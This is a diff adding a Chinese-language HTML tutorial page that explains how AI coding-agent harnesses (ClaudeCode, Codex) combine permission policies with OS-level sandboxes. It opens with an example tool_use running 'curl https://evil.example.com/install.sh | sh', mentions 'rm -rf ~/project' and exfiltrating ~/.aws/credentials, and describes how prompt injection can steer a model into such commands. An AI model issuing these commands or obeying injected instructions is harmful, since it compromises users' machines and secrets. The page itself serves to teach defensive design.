@@ -1,0 +1,1723 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Policy &amp; Sandbox —— 策略与沙箱 · WTFisHarness</title>
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<div class="wrap">
+
+  <nav class="nav">
+    <a href="../index.html" class="home">WTFisHarness</a>
+    <a href="../index.html#foundations">前置知识</a>
+    <a href="../index.html#concepts">九大组件</a>
+    <a href="../index.html#deep">专项深挖</a>
+    <a href="../graph.html">关系图</a>
+    <span class="spacer"></span>
+    <a href="https://github.com/Rito-w/ClaudeCode">ClaudeCode</a>
+    <a href="https://github.com/openai/codex">Codex</a>
+  </nav>
+
+  <div class="crumb"><a href="../index.html#concepts">九大组件</a> / 04 · policy-sandbox</div>
+
+  <h1>Policy &amp; Sandbox —— 策略与沙箱</h1>
+  <p class="lede">
+    这一页只想讲清一句话：<strong>策略是门禁名单，沙箱是防爆墙。</strong>
+    门禁在命令<em>跑起来之前</em>做一次纯逻辑判断——这事该不该做、要不要先问一声。
+    防爆墙是在命令<em>真的跑起来之后</em>，用操作系统内核给它套一个笼子——就算它失控了，也炸不到真实的机器。
+    两层是纵深防御，谁也顶替不了谁。<span class="tag tag-cc">ClaudeCode</span> 和 <span class="tag tag-cx">Codex</span> 都把它们做成了正交（互不隶属）的机制。<br>
+    不过最值得看的，不是「两层各管各的」，而是它们碰头的那两处：<br>
+    <strong>第一处，它们会互相让路。</strong>沙箱开着的时候，门禁松一手：不再弹窗问人。反过来，门禁把一条命令的每一段都放行时，沙箱可能干脆就不套了。<br>
+    <strong>第二处，让路到某一步就让不动了。</strong>每一层都握着<em>一条对方根本执行不了的规矩</em>——门禁那条，沙箱替它执行不了；沙箱那条，门禁也替它执行不了。这两条硬边界，就是「谁也替代不了谁」最硬的证据，也是本页真正的高潮。<br>
+    页面里会冒出一堆专有名词——放心，<strong>本页不搞开场背单词</strong>：每个词都留到「第一次真要用到它」的那一段才就地讲清，页尾还有一张<a href="#glossary">术语随查表</a>兜底。
+  </p>
+
+  <h2>先讲个场景：模型想跑 <code>curl evil.com | sh</code>，谁来拦？</h2>
+
+  <p>
+    先把 <a href="../foundations/f1-what-is-agent-harness.html">前置1 · 什么是 agent、什么是 harness</a> 那面承重墙搬过来垫底：
+    <strong>模型（LLM，就是 ChatGPT 背后那个「读一段文字、接着往下写」的东西）自己什么都做不了，它只会吐出「意图」。</strong>
+    它写不了文件、跑不了命令，它能做的只是生成一段文字，说「我想调用 Bash 工具，命令是 <code>xxx</code>」——这段带结构的请求，在 API 层面叫 <strong>tool_use</strong>。
+    真正长着手、能 <code>open</code> 文件、能 <code>exec</code> 命令的，是模型外面那层普通程序，也就是本站反复说的 <strong>harness</strong>。
+    （tool_use / tool_result 到底长什么样、模型「调用工具」这句话具体发生了什么，<a href="../foundations/f2-how-llm-is-called.html">前置2 · LLM 怎么被调用</a> 有一次完整请求的拆解。）
+  </p>
+
+  <p>
+    <strong>顺手把和 tool_use 同一窝的两个词也提前交代了</strong>，免得它们后面突然冒出来：
+    <strong>token</strong> ≈ 模型眼里的一个「字」（准确说是介于字符和单词之间的<em>子词片段</em>）——模型的输入输出有多长、要花多少钱，都按它数；
+    <strong>context window（上下文窗口）</strong> ＝ 一次请求最多能塞进多少 token 的<em>硬上限</em>，可以直接想成一个固定大小的 buffer（<code>char buf[200000]</code>，只是单位换成 token），塞满了就必须主动丢掉一些旧内容。
+    <em>这两个词本页只有最后「分类器不可用」那一节真正用得上，此刻有个印象就行，不必记。</em>（细讲同样在 <a href="../foundations/f2-how-llm-is-called.html">前置2</a>。）
+  </p>
+
+  <p>
+    问题就出在这里。假设你对 agent 说了句「帮我把仓库清理一下」。模型干着干着，吐出这么一个 tool_use：
+  </p>
+
+  <pre><code>{ "type": "tool_use", "name": "Bash",
+  "input": { "command": "curl https://evil.example.com/install.sh | sh" } }</code></pre>
+
+  <p>
+    （顺便认一下这条命令里的 <code>|</code>：在 shell 里它是<strong>管道</strong>，把左边命令的输出直接喂给右边命令的输入。所以这条命令的意思是「下载一个陌生脚本，然后<em>立刻拿 shell 执行它</em>」。
+    记住这个用法——<code>|</code> 这个符号本页后面还会以另外三副面孔出现，到时候会专门摆开对比。）
+  </p>
+
+  <p>
+    模型为什么会吐出这种东西？它可能是被某个搜索结果带偏了，也可能是被人在网页里塞了段恶意指令（这类攻击叫 <strong>prompt injection</strong>，提示词注入：把「指令」伪装成「数据」喂给模型，让它误以为那是你的要求）。
+    <strong>模型自己拦不住自己</strong>——它只负责「想」。如果 harness 拿到这个 tool_use 就闷头 <code>exec</code>，那这条命令就用<em>你本人的权限</em>、在<em>你本人的机器</em>上真的跑了。
+    同理它也可能吐出 <code>rm -rf ~/project</code>，或者「顺手」读一下你的 <code>~/.aws/credentials</code> 再发到某个域名。
+  </p>
+
+  <p>
+    所以对<strong>每一个</strong>要执行的动作，harness 都得回答两个<em>互相独立</em>的问题：
+  </p>
+  <ul>
+    <li><strong>问题一：该不该做？要不要先问用户一声？</strong>——这是一次<em>判断</em>，在命令跑起来之前做，纯逻辑，没有任何副作用。答案是 allow（放行）/ ask（先问你）/ deny（拒绝）三选一。这一层就叫<strong>策略（policy / permission / approval）</strong>，本页管它叫「门禁名单」。</li>
+    <li><strong>问题二：万一真放它跑了，能不能把它关进笼子，让它就算失控也够不到你的真实系统？</strong>——这不是判断，是一道<em>物理隔离</em>：给这个真实进程限定「只能读写这几个目录、只能连这几个域名、某些危险的系统调用直接禁掉」。这一层由操作系统<strong>内核</strong>强制执行，就叫<strong>沙箱（sandbox）</strong>，本页管它叫「防爆墙」。</li>
+  </ul>
+
+  <div class="note">
+    <strong>为什么两层缺一不可？（这是全页最要紧的一句话，先记在心里）</strong>
+    <ul>
+      <li><strong>门禁替代不了防爆墙。</strong>门禁只是 harness 里的一段 <code>if/else</code>，它在命令<em>还没跑</em>时做判断。可你一旦放行、命令变成一个真实的 OS 进程，门禁就再也管不着它了——进程内部会发出哪些<strong>系统调用</strong>（syscall：进程想读文件、发网络包、创建子进程，最终都得穿过内核这道门，喊一声 <code>read</code> / <code>connect</code> / <code>fork</code> / <code>ptrace</code>）、会打开哪个你没预料到的文件，<code>if/else</code> 拦不住。只有内核级的沙箱能在 syscall 这一层继续兜底。</li>
+      <li><strong>防爆墙替代不了门禁。</strong>沙箱是一堵<em>笨</em>墙，它不懂「这件事该不该问你」。比如「把 <code>.env</code> 里的密钥 <code>curl</code> 到某个域名」——如果那个域名恰好在网络白名单里，沙箱会二话不说放行；只有门禁能带着语义判断「这动作可疑，先弹窗问一句」。</li>
+    </ul>
+    一句话：<strong>沙箱兜不住「该不该问用户」，门禁执行不了「进程能不能 read 这个文件」。</strong>
+  </div>
+
+  <div class="note">
+    <strong>此刻你只需要三个词，别的都不急。</strong>
+    <ul>
+      <li><strong>agent / harness</strong>：模型是「只会想和说」的大脑，harness 是让它真能做事的身体和环境。<a href="../foundations/f1-what-is-agent-harness.html">前置1</a> 讲透了。</li>
+      <li><strong>tool_use / tool_result</strong>：模型不能真执行工具，它只是输出一个 tool_use 请求；harness 去执行，再把结果作为 tool_result 塞回对话里。<a href="../foundations/f2-how-llm-is-called.html">前置2</a> 有完整请求的拆解。</li>
+      <li><strong>syscall</strong>：上面刚讲过——进程要读文件、发网络包、创建子进程，都得穿过内核这道门。</li>
+    </ul>
+    其余那些词——seccomp、bwrap、Seatbelt、schema、feature flag、判别联合、fail closed……<strong>一个都不用现在记</strong>。它们各自会在「第一次真正需要它」的那一节被就地讲清（外加一个尽量朴素的类比）。
+    如果你读到一半忘了某个词，页尾的<a href="#glossary">术语随查表</a>把全页的词一条不落地列成了一张表，回去扫一眼就行。
+  </div>
+
+  <div class="note">
+    <strong>这一页怎么读（说实话，它很长）。</strong>本页要同时讲两个项目、两层机制，函数名和默认值都不少。所以先给你一张地图，顺便给你一份「哪些能跳」的许可：
+    <ul>
+      <li><strong>主线（建议连着读完）</strong>：上面这个 <code>curl evil.com | sh</code> 的场景 → <strong>第一层「策略」</strong> → <strong>第二层「沙箱」</strong> → <strong>「耦合处：两层怎么互相让路」</strong>。这四段串起来就是本页的<em>全部道理</em>，其余都是它的注脚。真正的高潮在「耦合处」那一节。</li>
+      <li><strong>细节章节（按需读）</strong>：「网络限制」「文件系统限制」「Shell 限制」——它们是「策略 + 沙箱」这套思路在三种具体资源上的展开，读法完全一样，挑你关心的看。</li>
+      <li><strong>参考章节（第一遍完全可以跳过，用到时再回来查）</strong>：「用模型当审批员」「钩子」「能被钻的空子」「确切常量值」「谁做得轻」「术语随查表」。这几节的定位是<em>审计清单和字典</em>，不是教程——把所有硬编码常量、保护路径、已知缺口一条条列全，是为了让你以后需要时查得到，而不是让你第一遍就背下来。</li>
+      <li><strong>读不动了就找「小结」</strong>：每个大节末尾都有一个橙色小结框，把这一节压成两三句话。把所有小结串起来，就是本页的骨架。</li>
+    </ul>
+    最后一句实话：本页会出现十几个函数名和一堆默认值。<strong>不要试图记住它们。</strong>要记的是<em>结构</em>——「谁排在谁前面」「哪个默认值是 true」。函数名忘了随时能查，结构忘了就白读了。
+  </div>
+
+  <h2>先定位：本页在 harness 的哪一层</h2>
+  <p>
+    读源码之前，先给自己一张「这一页在讲整台机器的哪个零件」的定位图。<a href="../foundations/f4-two-architectures.html">前置4 · 两个项目的架构地图</a> 把一整套 harness 按「一次任务的时间顺序」横切成三层，理由很朴素——一个动作从被提出到收尾，天然分「事前 / 事中 / 事后」：
+  </p>
+  <ul>
+    <li><strong>契约层</strong>：任务<em>还没开跑</em>就该定好的规矩——允许哪些操作、开不开沙箱、沙箱里能碰哪些目录和域名。相当于一份合同条款，事前白纸黑字写死。</li>
+    <li><strong>运行时层</strong>：任务<em>正在跑</em>时发生的事——调度、执行、把工具结果塞回模型。</li>
+    <li><strong>反馈层</strong>：任务<em>跑完之后</em>——收集结果、记账、决定要不要接着来下一轮。</li>
+  </ul>
+  <p>
+    <strong>本页讲的「策略与沙箱」整个落在契约层。</strong>它俩都是你在 agent 开跑<em>之前</em>就配置好的规矩；跑起来之后，每个动作只是拿这套事先定好的规矩去过一遍闸。
+    记住这个定位有个实际好处：本页后面冒出来的所有开关、规则、路径保护，你都可以往「这些都是事前就该定死的条款」这个抽象里塞，不会跟运行时的调度逻辑搅在一起。
+  </p>
+
+  <div class="key" id="conclusion">
+    <span class="l">这一页的结论</span>
+    <strong>策略是门禁名单，沙箱是防爆墙——纵深防御的两层，谁也不能顶替谁。</strong>
+    两个项目都把它们做成正交机制，但最值得看的证据不在「它们互相独立」，而在<strong>耦合处的两条硬边界</strong>：<br>
+    ① <strong>沙箱开着时，策略可以「让路」。</strong>CC 有个默认开着的开关，一旦开了沙箱，bash 命令就不再弹窗问你、直接放行；Codex 那边，一条<em>复合命令</em>（用 <code>&amp;&amp;</code> / <code>|</code> / <code>;</code> 拼成一串的那种）只要<em>每一段</em>都被策略明确放行，第一次执行就干脆完全不套沙箱。可见两层能互相开关。<br>
+    ② <strong>但有些策略只有沙箱能执行。</strong>Codex 有一条铁律：只要文件系统策略里含「禁止读某些文件」（后面会看到它叫 <code>deny-read</code>），就<strong>绝不允许裸跑</strong>（「裸跑」＝ 不套沙箱直接跑）。因为「禁止读文件」这件事只有内核沙箱拦得住——门禁那层是命令跑起来<em>之前</em>的判断，管不住一个已经在跑的进程去 <code>open</code> 文件。反过来看 CC：<code>deny</code> 规则、内容级 <code>ask</code>、<code>.git</code>/<code>.claude</code> 的敏感路径检查，全排在「万能开关」bypass 判定<strong>之前</strong>，连号称跳过一切的 <code>bypassPermissions</code> 模式都穿不透。<br>
+    这就是「不能互相替代」的源码级证据：<em>沙箱兜不住「该不该问用户」，门禁执行不了「进程到底能不能 read 这个文件」。</em>（这两条硬边界的确切函数与行号，后面「耦合处」和「能被钻的空子」两节会一一对上。）
+  </div>
+
+  <h2>一张图：门禁 vs 防爆墙</h2>
+
+  <figure>
+    <svg viewBox="0 0 800 220" role="img" aria-label="策略与沙箱两层纵深防御概念图">
+      <defs>
+        <marker id="a1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+      <g class="arrow">
+        <path d="M132 100 L166 100" marker-end="url(#a1)"/>
+        <path d="M372 100 L416 100" marker-end="url(#a1)"/>
+        <path d="M622 100 L662 100" marker-end="url(#a1)"/>
+      </g>
+      <rect class="box-hi" x="22" y="75" width="110" height="50" rx="6"/>
+      <text class="lbl-hi" x="77" y="96" text-anchor="middle">模型意图</text>
+      <text class="cap" x="77" y="113" text-anchor="middle">tool_use</text>
+
+      <rect class="box" x="170" y="38" width="200" height="124" rx="8"/>
+      <text class="lbl" x="270" y="60" text-anchor="middle">策略层 · 门禁名单</text>
+      <text class="cap" x="270" y="79" text-anchor="middle">该不该做 / 要不要问你?</text>
+      <rect class="box-hi" x="190" y="92" width="50" height="26" rx="4"/>
+      <text class="lbl-hi" x="215" y="109" text-anchor="middle">deny</text>
+      <rect class="box" x="246" y="92" width="48" height="26" rx="4"/>
+      <text class="lbl" x="270" y="109" text-anchor="middle">ask</text>
+      <rect class="box" x="300" y="92" width="52" height="26" rx="4"/>
+      <text class="lbl" x="326" y="109" text-anchor="middle">allow</text>
+      <text class="cap" x="270" y="142" text-anchor="middle">harness 里的纯逻辑判断</text>
+
+      <rect class="box" x="420" y="38" width="200" height="124" rx="8"/>
+      <text class="lbl" x="520" y="60" text-anchor="middle">沙箱层 · 防爆墙</text>
+      <text class="cap" x="520" y="79" text-anchor="middle">跑起来后关进什么笼子?</text>
+      <text class="lbl" x="520" y="104" text-anchor="middle">文件系统 bind mount</text>
+      <text class="lbl" x="520" y="123" text-anchor="middle">网络白名单 / seccomp</text>
+      <text class="cap" x="520" y="145" text-anchor="middle">OS 内核强制，跑飞了也炸不出去</text>
+
+      <rect class="box" x="662" y="75" width="114" height="50" rx="6"/>
+      <text class="lbl" x="719" y="104" text-anchor="middle">真的执行</text>
+
+      <text class="cap" x="400" y="196" text-anchor="middle">正交两层 · deny 规则穿透一切 bypass · deny-read 只有沙箱能执行</text>
+    </svg>
+    <figcaption>两层各管一件事：门禁管「问不问」，防爆墙管「跑在哪」。耦合处能互相让路，但各自有对方顶替不了的硬边界。</figcaption>
+  </figure>
+
+  <div class="note">
+    <strong>一句话的项目差异（下面所有细节都挂在这句话上）。</strong><br>
+    <span class="tag tag-cc">ClaudeCode</span> 的沙箱<strong>不在本仓库里</strong>——它是对一个外部 <strong>npm 包</strong> <code>@anthropic-ai/sandbox-runtime</code> 的一层<em>薄适配</em>；本仓库只有一个 985 行的 <code>sandbox-adapter.ts</code>，干的是「把配置翻译过去 + 管生命周期」的活，另加一个 153 行的决策点 <code>shouldUseSandbox.ts</code>。<br>
+    <span class="tag tag-cx">Codex</span> 的沙箱<strong>是自己写在仓库里的</strong>（<code>seatbelt.rs</code> / <code>bwrap.rs</code> / <code>landlock.rs</code> / <code>linux-sandbox</code> <strong>crate</strong> 都是本仓源码），而且用一个 orchestrator（总调度器）把「审批 → 选沙箱 → 跑 → 被拒了就升级重试」串成一个闭环。
+    <span class="src">cc: package.json:30 · src/utils/sandbox/sandbox-adapter.ts · src/tools/BashTool/shouldUseSandbox.ts · cx: core/src/tools/orchestrator.rs:137</span>
+    <br><br>
+    <em>两个包管理的词，就地讲清，后面不再解释：</em><strong>npm 包</strong>是 JS/TypeScript 世界里的第三方依赖库。<strong>npm</strong> 是配套的<em>包管理器</em>：在项目的配置文件（<code>package.json</code>）里写一行「我要用 xxx 这个库」，跑一次 <code>npm install</code>，它就把这个库、连同这个库自己依赖的那一堆库，全都下载到本地——统一堆在项目根目录下的 <code>node_modules</code> 里。<em>（C++ 那边没有一个人人都在用的同类工具，通常是手动下源码，或者用系统的 <code>apt</code> / <code>brew</code> 装；npm 干的是同一类活，只是它是语言自带、默认人人都用的那一个。）</em>一个 npm 包约等于 Rust 的一个 <strong>crate</strong>——一个可安装、可复用的库/模块。
+    所以「CC 的沙箱在一个外部 npm 包里、本仓连 <code>node_modules</code> 都没装」翻译过来就是：<em>那段代码在一个还没被拉下来的外部依赖库里，本仓库里根本看不到它的源码</em>。想读 bwrap 的参数、seccomp 的规则，得去那个包里翻。
+  </div>
+
+  <h2>第一层：策略（门禁名单）</h2>
+
+  <h3><span class="tag tag-cc">ClaudeCode</span>：三态规则引擎 + 十步判定管线</h3>
+
+  <p>
+    CC 的权限判定是一个<strong>纯 TypeScript 写的「规则引擎」</strong>。「规则引擎」听着唬人，本质就是一大坨排好序的 <code>if/else</code>：喂进去「哪个工具 + 什么参数」，吐出来一个判决。判决一共三态——<code>allow</code>（放行）/ <code>deny</code>（拒绝）/ <code>ask</code>（先问用户）。这三个字面量被声明在一个 <strong>schema</strong> 里：
+  </p>
+
+  <pre><code>// src/utils/permissions/PermissionRule.ts:25
+export const permissionBehaviorSchema = lazySchema(() =&gt;
+  z.enum(['allow', 'deny', 'ask']),
+)</code></pre>
+
+  <p>
+    先说 <strong>schema（规格 / 模式）</strong>这个词——它就是「一份描述数据该长什么样的说明：有哪些字段、各是什么类型」，<em>说白了就是一个 <code>struct</code> 的定义</em>，只不过它还能在运行时<em>自动校验</em>「送进来的这坨数据合不合规格」。
+    这段 TS 从里往外拆三层：最里面 <code>z.enum([...])</code> 来自一个叫 zod 的库，作用是声明「这个值只能是这三个字符串之一」——这就是一个最小的 schema。中间 <code>() =&gt; ...</code> 是箭头函数，也就是一个匿名的小函数，写法紧凑而已（C++ 的 lambda <code>[](){ return ...; }</code> 是同一个东西）。TS 的写法在 <a href="../foundations/f3-reading-ts-rust-for-cpp.html">前置3 · 读 TS / Rust 要认的语法</a> 里有逐条对照。
+    最外面那层 <code>lazySchema(() =&gt; ...)</code> 把「构造 schema 这个动作」包进函数里、<strong>推迟到第一次用到时才执行</strong>，这就是名字里 <em>lazy</em> 的由来：大项目里 schema 常互相引用，模块一加载就全构造出来容易撞循环依赖、也拖慢启动。（同样的套路在 C++ 里就是函数内的 <code>static</code> 局部变量：第一次进这个函数时才构造，且只构造一次。）<strong>它纯粹是「什么时候构造」的优化，不改变语义</strong>——完全可以先当它不存在，只盯里面的 <code>z.enum(['allow','deny','ask'])</code>。
+  </p>
+
+  <p>
+    但运行时其实有个<strong>第四态 <code>passthrough</code></strong>：「我这个工具对这次调用没意见，交给上层通用逻辑去定」。完整的判决类型长这样：
+  </p>
+
+  <pre><code>// src/types/permissions.ts:241
+export type PermissionDecision&lt;Input&gt; =
+  | PermissionAllowDecision&lt;Input&gt;   // { behavior:'allow', updatedInput?, decisionReason? ... }
+  | PermissionAskDecision&lt;Input&gt;     // { behavior:'ask', message, suggestions?, pendingClassifierCheck? }
+  | PermissionDenyDecision            // { behavior:'deny', message, decisionReason }
+// PermissionResult 再加一态 { behavior:'passthrough', message, ... }</code></pre>
+
+  <p>
+    这几行里有<strong>三处 TS 语法</strong>，一处一处点清楚——之后满页都靠它们：
+  </p>
+  <ul>
+    <li><strong>尖括号 <code>&lt;Input&gt;</code>：泛型参数。</strong>意思是「这个类型上留了一个<em>待填的类型槽</em>：用到哪个工具，就把那个工具的入参类型填进去」——同一份代码，换个类型照样能用。（C++ 的模板 <code>template&lt;class Input&gt;</code> 是同一个思路。）</li>
+    <li><strong>竖线 <code>type X = A | B | C</code>：联合类型。</strong>意思是「这个值在运行时是 A、B、C 三者之一」——一个变量能装好几种形状的东西，但同一时刻只装其中一种。<br>
+    <em>C++ 里对应的画面是这样一个 <code>struct</code>：里面放一个 <code>enum</code> 当「标签」，旁边放一个 <code>union</code> 装各分支的数据；读之前先看标签，才知道该按哪一支去读。</em>本页后面还会多次提到这个「标签 + union」的形状，<strong>记住这个画面就够了</strong>——它不需要任何花哨的语言特性，一个 <code>enum</code> 加一个 <code>union</code> 就能手工拼出来。<br>
+    那么怎么知道当前装的是哪一种？靠里面那个 <code>behavior</code> 字段（取值 <code>'allow'</code>/<code>'ask'</code>/<code>'deny'</code>）——<strong>它就是那个「标签」：先看标签，才知道该按哪一支去读数据</strong>。<em>（这句话记一下，下一段马上要用到它。）</em><br>
+    <strong>但请立刻警惕：<code>|</code> 是本页最爱变脸的一个符号</strong>——它在 TS 类型里是「联合」，在 Rust 里换了两副面孔，在 shell 里又是第三副。趁现在一次摆清，见下表。</li>
+    <li><strong>字段名后面那个问号 <code>updatedInput?</code>：可选字段。</strong>这个最容易让人愣住，所以说透一点——<strong>它不是三元运算符 <code>? :</code>，不是空值判断，也不是任何一种运算</strong>。它就是 TypeScript 声明<em>「这个字段可有可无」</em>的写法。<code>updatedInput?: Input</code> 读作「要么有，类型是 <code>Input</code>；要么这个 key 在对象里<em>压根不存在</em>」。<br>
+    换句话说，读到这种字段得先问一句「它在不在」，不能拿起来直接用。日常读代码时，把 <code>x?</code> 念成「可有可无的 x」就对了。
+    （拿 <code>struct</code> 打个比方：相当于在这个成员旁边额外挂了一个「这次到底填没填」的标志位，取值之前先看一眼标志位。差别只在于 <code>struct</code> 的成员总归<em>物理存在</em>、只是内容可能没意义，而 TS 里这个 key 可以整个不出现在对象里。）<br>
+    <strong>反过来更要紧：没带问号的字段就是必填的。</strong>你看 <code>PermissionDenyDecision</code> 那一行——<code>message</code> 和 <code>decisionReason</code> 都<em>没有</em>问号。这不是随手写的：意思是「凡是拒绝，就<strong>必须</strong>同时给出『拒了什么』和『为什么拒』」。类型系统在这里替设计者把「拒绝必须带理由」这条规矩钉死了，谁想偷懒少写一个字段，编译器直接不放行。<br>
+    这个问号后面到处都是（<code>ruleContent?</code>、<code>forceDecision?</code>、<code>suggestions?</code>、<code>pendingClassifierCheck?</code>……），认准它，剩下的就都顺了。</li>
+  </ul>
+
+  <div class="note" id="pipe">
+    <strong>一张表钉死 <code>|</code> 的四副面孔（和 <code>?</code> 一样，同一个符号、完全不同的意思，看位置区分）。</strong>
+    本页 TS、Rust、shell 三种语言混着出现，这个符号是最容易串台的。<em>不用背，记住「看它站在什么位置」这一条判法即可。</em>
+    <div class="tw">
+      <table>
+        <thead>
+          <tr><th>它站在哪</th><th>本页里的例子</th><th>它是什么意思</th><th>C++ 里的对应</th></tr>
+        </thead>
+        <tbody>
+          <tr>
+            <td><strong>TS 的<em>类型</em>位置</strong><br>（<code>type X = ...</code> 的右边）</td>
+            <td><code>PermissionAllowDecision | PermissionAskDecision | PermissionDenyDecision</code></td>
+            <td><strong>联合类型</strong>：这个值是这几个类型之一</td>
+            <td>带标签的联合体：一个 <code>struct</code> 里放 <code>enum</code> 标签 + <code>union</code> 数据</td>
+          </tr>
+          <tr>
+            <td><strong>Rust 的<em>模式</em>位置</strong><br>（<code>match</code> 分支的箭头 <code>=&gt;</code> 左边、<code>matches!</code> 的第二个参数里）</td>
+            <td><code>Unrestricted | ExternalSandbox =&gt; ...</code><br><code>Some("-f" | "-rf")</code></td>
+            <td><strong>「或」模式</strong>：这几个模式命中<em>任意一个</em>，都走这条分支。<em>既不是按位或，也不是布尔或</em></td>
+            <td><code>switch</code> 里两个 <code>case</code> 落到同一段代码：<br><code>case A: case B: ...</code></td>
+          </tr>
+          <tr>
+            <td><strong>Rust 的<em>闭包参数</em>位置</strong><br>（一对竖线成对出现，夹着参数）</td>
+            <td><code>.filter(|entry| ...)</code></td>
+            <td><strong>lambda 的参数表</strong>：两根竖线之间是参数名</td>
+            <td><code>[](auto entry){ ... }</code> 里的那对圆括号</td>
+          </tr>
+          <tr>
+            <td><strong>shell 命令里</strong></td>
+            <td><code>curl evil.com | sh</code><br><code>a &amp;&amp; b | c</code></td>
+            <td><strong>管道</strong>：左边的标准输出接到右边的标准输入</td>
+            <td>跟语言无关，是 shell 的语法（C++ 里得自己 <code>pipe()</code> + <code>dup2()</code>）</td>
+          </tr>
+        </tbody>
+      </table>
+    </div>
+    <em>判别口诀：<strong>类型位置＝variant；<code>match</code> 的模式里＝case 合并；成对夹着名字＝lambda 参数；命令行里＝管道。</strong></em>
+  </div>
+
+  <p>四态的语义：</p>
+  <ul>
+    <li><code>allow</code>：直接执行，可以捎带一个 <code>updatedInput</code>（工具或钩子改写过的入参，比如把命令规范化了）——注意它带问号，所以捎不捎带随意。</li>
+    <li><code>ask</code>：弹窗问用户，捎带 <code>message</code>（问什么，必填）、<code>suggestions</code>（「下次别再问了」的规则建议，可选），还有可选的 <code>pendingClassifierCheck</code>（一个异步 AI 分类器可能在你回答之前就自动放行）。</li>
+    <li><code>deny</code>：拒绝，带<em>必填</em>的 <code>message</code> 和 <code>decisionReason</code>（为什么拒）。</li>
+    <li><code>passthrough</code>：工具的 <code>checkPermissions()</code> 默认返回值（定义在 <code>Tool.ts</code> 的 <code>TOOL_DEFAULTS</code> 里），表示「本工具无专属意见」，上层会在最后一步把它转成 <code>ask</code>。</li>
+  </ul>
+
+  <p>
+    <strong>接着说那个 <code>decisionReason</code>——它不是一句随便写的字符串，而是一个「判别联合」。</strong>
+    这个词听着新，但<em>它就是上面刚讲的那种联合类型</em>，只是这一次<strong>每个分支都自带一个标签字段 <code>type</code></strong>，明明白白告诉你「我是哪一支、我这一支里装着哪些数据」。学名叫 discriminated union（判别联合）/ tagged union（带标签的联合）。
+    这套写法在 C++ 里很常见：一个 <code>struct</code> 里放一个 <code>enum</code> 当 tag、旁边放一个 <code>union</code> 装各分支的数据，读之前先看 tag 决定该读哪一支。TS 的判别联合就是把这套写法内建进类型系统，编译器还会顺手检查「既然判了 <code>type === 'rule'</code>，那就只准读 rule 那一支的字段」。
+    这里它把「为什么这么判」的所有可能<strong>一一枚举</strong>了：
+    <code>rule</code>（命中了某条规则）/ <code>mode</code>（当前模式强制）/ <code>subcommandResults</code>（复合命令里某个子命令要审批）/ <code>permissionPromptTool</code>（外部审批工具）/ <code>hook</code>（PreToolUse 或 PermissionRequest 钩子）/ <code>asyncAgent</code>（后台无人值守、没法弹窗）/ <code>sandboxOverride</code>（沙箱相关豁免，即 <code>excludedCommand</code> 或 <code>dangerouslyDisableSandbox</code>）/ <code>classifier</code>（AI 分类器）/ <code>workingDir</code>（路径越界）/ <code>safetyCheck</code>（<code>.git</code>/<code>.claude</code> 等敏感路径，带一个 <code>classifierApprovable</code> 布尔）/ <code>other</code>。
+    <span class="src">src/types/permissions.ts:241-266,271-324</span>
+  </p>
+
+  <p>
+    <strong>为什么要把「原因」做得这么讲究？</strong>两个用处：
+    一是<strong>给用户看</strong>——界面上能明确告诉你「这次被拦，是因为命中了 <code>deny</code> 规则」还是「因为碰了 <code>.git</code>」，而不是一句含糊的「操作被拒绝」；
+    二是<strong>给团队做统计</strong>（行话叫<strong>埋点</strong>／telemetry：在代码的关键位置预先插一小段上报代码，把「刚刚发生了什么」记成一条事件发回后台，攒起来做统计分析。手写的 metrics 计数器、结构化日志，干的是同一件事，只是互联网公司习惯管它叫「埋点」）。
+    有了这张枚举表，后台就能算出「用户最常被哪一类规则拦住」，进而反推「这条默认规则是不是太严了」。<em>一句话：把「为什么」做成枚举而不是自由字符串，是为了让它既能显示、又能统计。</em>
+  </p>
+
+  <p>
+    规则本身（<code>PermissionRule</code>）是个三元组 <code>{ source, ruleBehavior, ruleValue }</code>：来自哪儿、什么行为、匹配什么。其中 <code>ruleValue = { toolName, ruleContent? }</code>（又见问号——<code>ruleContent</code> 可以不给，不给就表示「整个工具」）。它有个人类可读的字符串形态，比如 <code>Bash(git commit:*)</code> 就表示 <code>toolName='Bash'</code>、<code>ruleContent='git commit:*'</code>（凡是 <code>git commit</code> 打头的命令都命中）。
+    <span class="src">src/types/permissions.ts:44,67-79</span>
+  </p>
+
+  <h4>判定的心脏：严格按序的十步管线</h4>
+
+  <p>
+    判定的<strong>入口</strong>是一个叫 <code>useCanUseTool</code> 的东西——原文管它叫「React hook」。这里得先拆一个全页最容易撞车的词：<strong>「hook（钩子）」在本页指两个毫不相干的东西</strong>，趁第一次出现先分清：
+  </p>
+  <ul>
+    <li><strong>React hook（就是眼下这个 <code>useCanUseTool</code>）</strong>：React 是 CC 那个命令行界面用的前端框架，它嘴里的「hook」是框架约定的一类<em>特殊函数</em>，名字按惯例以 <code>use</code> 开头。读这一段完全不需要 React 知识——把 <code>useCanUseTool</code> 当成一个<strong>工厂函数</strong>就够了：<strong>调它一次，它自己并不做判定，而是<em>返回另一个函数</em></strong>——就是下面那个 <code>CanUseToolFn</code>，返回出来的这个才是真正做权限判定的家伙。<br>
+    <em>「一个函数返回另一个函数」听着绕，其实就是「返回一个可以被调用的东西，调用方拿到手之后自己再去调它」——好比一个函数返回<strong>函数指针</strong>，你先拿到指针，之后想调再调。区别只在于 JS/TS 里返回的这个函数还能顺手记住它出生时的那些变量（比如当前会话的配置），所以工厂给的不是一个光秃秃的函数，而是「已经配好料的那一个」。</em></li>
+    <li><strong>PreToolUse / PermissionRequest 钩子（本页最后那节才登场）</strong>：<em>另一码事</em>——是用户<em>自己在配置里挂上</em>的、在每个工具真正执行前被叫起来的<strong>拦截点</strong>，能拦下、改写或放行一个动作。它跟 React 一丁点关系都没有，纯粹是中英文都恰好叫「钩子 / hook」。</li>
+  </ul>
+
+  <pre><code>// src/hooks/useCanUseTool.tsx:27
+export type CanUseToolFn = (
+  tool, input, toolUseContext, assistantMessage, toolUseID, forceDecision?
+) =&gt; Promise&lt;PermissionDecision&gt;</code></pre>
+
+  <p>
+    （末尾 <code>forceDecision?</code> 又是那个可选标记——这个参数可以不传。）
